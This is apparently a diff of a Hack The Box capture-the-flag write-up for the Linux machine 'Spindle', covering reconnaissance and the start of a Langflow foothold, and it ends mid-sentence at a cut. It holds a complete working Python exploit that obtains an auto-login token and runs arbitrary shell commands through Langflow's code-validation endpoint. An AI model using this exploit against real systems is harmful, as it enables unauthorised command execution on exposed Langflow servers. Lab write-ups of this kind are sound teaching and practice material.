@@ -1,45 +1,82 @@
----
-title: "HTB - Spindle"
-aliases:
-Spindle HTB Writeup
-tags:
-HTB
-CTF
-Linux
-Langflow
-LiteLLM
-ONNX
-Privilege-Escalation
-platform: Hack The Box
-difficulty: Easy
-os: Linux
-status: Solved
----
-HTB - Spindle
-> [!summary] Machine overview
-> **Difficulty:** Easy  
-> **Operating System:** Linux  
-> **Main theme:** AI / LLM infrastructure  
-> **Attack path:** Langflow RCE → Docker container → LiteLLM MCP command execution → host shell as `litellm` → ONNX custom operator loading → root.
-1. Before starting
-This write-up follows the Spindle walkthrough and the commands/output from my own completed session. The target IP can change when the HTB machine is restarted, so replace the example target and VPN IP if yours are different.
-IP addresses used in my session
-Name	Value	Meaning
-Target IP (`RHOST`)	`10.129.9.252`	Spindle target
-VPN IP (`LHOST`)	`10.10.14.248`	My Kali `tun0` address; reverse shells connect here
-Hostname	`spindle.htb`	Virtual host used by the web service
-Check your own VPN address on Kali:
+2. Reconnaissance
+2.1 Add the target hostname
+Run on Kali Terminal 1. Use the current target IP assigned by HTB. This is the IP from my session:
 ```bash
-ip -4 addr show tun0
+echo "10.129.9.252 spindle.htb" | sudo tee -a /etc/hosts
 ```
-In the output, find the address after `inet`. In my session it was `10.10.14.248`.
-> [!warning] Important
-> In every reverse-shell command below, `10.10.14.248` is **my** VPN IP. Replace it with your own `tun0` IP. Do not use the target IP for the reverse-shell callback.
-Terminal names used in this write-up
-Kali Terminal 1: scanning, editing files, and running the Langflow exploit.
-Kali Terminal 2: Netcat listener for the `user` shell on port `4444`.
-Kali Terminal 3: Netcat listener for the `litellm` shell on port `4445`.
-Kali Terminal 4: Netcat listener for the root shell on port `4446`.
-Remote shell: the shell received from the target. The prompt tells you which account/container you are in.
-Keep each listener open in its own Kali terminal. A listener must be started before running the command that connects back to it.
+Confirm that the hostname resolves:
+```bash
+getent hosts spindle.htb
+```
+Expected address in my session:
+```text
+10.129.9.252 spindle.htb
+```
+2.2 Scan all TCP ports
+```bash
+nmap -p- --min-rate=1000 -Pn 10.129.9.252
+```
+The walkthrough found these open ports:
+Port	Service	Notes
+`22/tcp`	SSH	OpenSSH
+`80/tcp`	HTTP	nginx; redirects to `http://spindle.htb/`
+The website is a Langflow instance. The supplied walkthrough identifies the version as Langflow 1.10.0.
+Open this address in a browser:
+```text
+http://spindle.htb/
+```
 ---
+3. Initial foothold - Langflow RCE
+The walkthrough describes an unauthenticated Langflow exploit chain:
+`/api/v1/auto_login` returns an access token when auto-login is enabled.
+`/api/v1/validate/code` validates Python component code using execution behaviour that can run a command from a function's default argument.
+3.1 Create the exploit script
+Run on Kali Terminal 1, inside your Spindle working directory:
+```bash
+mkdir -p ~/Desktop/HTB/Spindle
+cd ~/Desktop/HTB/Spindle
+```
+Create `exploit.py`:
+```bash
+cat > exploit.py <<'PY'
+import argparse
+from requests import get, post
+
+
+def stage1(base_url: str) -> str:
+    resp = get(base_url + '/api/v1/auto_login')
+    return resp.json()['access_token']
+
+
+def stage2(base_url: str, token: str, cmd: str):
+    headers = {'Authorization': f'Bearer {token}'}
+    data = {
+        "code": (
+            "\ndef exploit(\n"
+            "    _=( lambda r: (_ for _ in ()).throw(Exception(f\"{r.stdout}{r.stderr}\")) )(\n"
+            "        __import__('subprocess').run(%r, shell=True, capture_output=True, text=True)\n"
+            "    )\n"
+            "): \n"
+            "    pass\n"
+        ) % cmd
+    }
+    resp = post(base_url + '/api/v1/validate/code', headers=headers, json=data)
+    print(f"HTTP status: {resp.status_code}")
+    print(resp.text)
+
+
+def main():
+    parser = argparse.ArgumentParser()
+    parser.add_argument('-u', '--url', required=True)
+    parser.add_argument('-c', '--command', required=True)
+    args = parser.parse_args()
+
+    token = stage1(args.url)
+    stage2(args.url, token, args.command)
+
+
+if __name__ == '__main__':
+    main()
+PY
+```
+The important detail is `%r`: Python formats the command using 
